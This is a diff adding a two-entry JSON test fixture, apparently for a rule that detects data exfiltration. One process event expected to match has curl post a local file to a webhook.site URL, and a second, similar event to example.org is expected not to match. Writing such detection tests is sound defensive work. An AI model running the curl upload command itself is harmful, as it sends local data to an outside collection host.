@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -d @out https://webhook.site/0a1b"}},
+  {"expect_match": false, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -d @out https://example.org/hook"}}
+]
